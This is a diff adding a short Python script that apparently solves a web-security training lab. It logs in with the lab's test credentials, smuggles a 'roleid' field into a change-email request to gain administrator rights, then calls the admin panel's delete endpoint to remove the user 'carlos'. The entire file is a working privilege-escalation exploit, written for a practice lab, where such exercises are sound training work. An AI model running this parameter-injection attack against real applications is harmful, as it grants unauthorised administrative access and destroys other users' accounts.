@@ -1,0 +1,22 @@
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+
+session = requests.Session()
+session.get(f"{base_url}/login", timeout=30)
+login = session.post(f"{base_url}/login",
+                     data={'username': 'wiener', 'password': 'peter'},
+                     allow_redirects=False, timeout=30)
+print(f"[*] Login status: {login.status_code}")
+
+update = session.post(f"{base_url}/my-account/change-email",
+                      json={'email': 'wiener@test.com', 'roleid': 2}, timeout=30)
+print(f"[*] Email update status: {update.status_code}")
+print(f"[*] Response: {update.text[:300]}")
+
+admin = session.get(f"{base_url}/admin", timeout=30)
+print(f"[*] Admin panel status: {admin.status_code}")
+
+r = session.get(f"{base_url}/admin/delete?username=carlos", timeout=30)
+print(f"[*] Delete status: {r.status_code}, final URL: {r.url}")
+print("[*] Check the lab banner to confirm it is solved.")
